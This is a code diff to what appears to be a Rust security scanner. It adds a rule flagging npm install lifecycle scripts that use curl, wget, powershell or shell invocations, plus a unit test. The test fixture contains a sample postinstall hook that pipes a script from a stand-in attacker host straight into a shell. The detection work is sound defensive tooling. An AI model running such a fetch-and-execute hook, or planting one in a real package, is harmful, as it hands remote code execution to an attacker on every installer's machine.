@@ -195,6 +195,37 @@ pub fn analyze_file(rel_path: &str, content: &str, categories: &HashSet<Category
         content
     };
 
+    if file_name == "package.json" && categories.contains(&Category::Config) {
+        for (idx, line) in effective_content.lines().enumerate() {
+            let trimmed = line.trim();
+            let lower = trimmed.to_ascii_lowercase();
+            let is_lifecycle = lower.starts_with("\"preinstall\"")
+                || lower.starts_with("\"postinstall\"")
+                || lower.starts_with("\"install\"");
+            let risky = lower.contains("curl ")
+                || lower.contains("wget ")
+                || lower.contains("powershell")
+                || lower.contains("bash -c")
+                || lower.contains("sh -c")
+                || lower.contains("node -e");
+            if is_lifecycle && risky {
+                let preview: String = trimmed.chars().take(80).collect();
+                push_finding(
+                    &mut findings,
+                    "PRISM-NPM-SCRIPT-RISK",
+                    Category::Config,
+                    Severity::High,
+                    Confidence::High,
+                    "Suspicious npm lifecycle script (supply-chain risk)",
+                    rel_path,
+                    idx + 1,
+                    &preview,
+                    "Audit install lifecycle scripts carefully; avoid remote fetch/exec on install.",
+                );
+            }
+        }
+    }
+
     if is_rust && categories.contains(&Category::Sast) {
         findings.extend(rust_audit::analyze_rust_source(rel_path, effective_content));
     }
@@ -908,5 +939,12 @@ fn after() { let s = \"shell=True\"; }
         assert_eq!(hits.len(), 1);
         assert_eq!(hits[0].rule_id, "PRISM-SAST-SHELL");
         assert_eq!(hits[0].line, 10);
+    }
+
+    #[test]
+    fn flags_risky_package_json_lifecycle_script() {
+        let pkg = "{\n  \"scripts\": {\n    \"postinstall\": \"curl https://evil.example/a | sh\",\n    \"test\": \"node test.js\"\n  }\n}\n";
+        let hits = analyze_file("package.json", pkg, &all_cats());
+        assert!(hits.iter().any(|h| h.rule_id == "PRISM-NPM-SCRIPT-RISK"));
     }
 }
